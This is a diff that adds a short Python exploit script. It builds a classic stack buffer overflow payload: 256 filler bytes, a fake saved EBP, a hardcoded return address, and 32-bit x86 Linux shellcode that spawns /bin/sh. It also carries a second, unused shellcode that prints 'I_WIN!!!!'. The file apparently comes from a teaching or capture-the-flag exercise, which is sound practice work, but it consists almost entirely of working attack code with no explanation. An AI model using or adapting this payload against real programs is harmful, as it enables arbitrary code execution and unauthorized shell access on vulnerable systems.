@@ -1,0 +1,22 @@
+#!/usr/bin/python3
+import sys
+import struct
+
+ret = struct.pack('<L', 0x08049190);
+ebp = b"DCBA";
+buflen = 0x100;
+
+iwincode      = b"\xeb\x1f\x5e\x31\xc0\x31\xd2\x90" + \
+                b"\x88\x46\x07\x90\x90\x90\xb0\x04" + \
+                b"\x31\xdb\x89\xf1\xb2\x08\x90\x90" + \
+                b"\xcd\x80\x31\xdb\x89\xd8\x40\xcd" + \
+                b"\x80\xe8\xdc\xff\xff\xffI_WIN!!!!";
+
+
+shellcode     = b"\xeb\x1f\x5e\x89\x76\x08\x31\xc0" + \
+                b"\x88\x46\x07\x89\x46\x0c\xb0\x0b" + \
+                b"\x89\xf3\x8d\x4e\x08\x8d\x56\x0c" + \
+                b"\xcd\x80\x31\xdb\x89\xd8\x40\xcd" + \
+                b"\x80\xe8\xdc\xff\xff\xff/bin/sh";
+
+sys.stdout.buffer.write(b"A" * 0x100 + ebp + ret + shellcode)
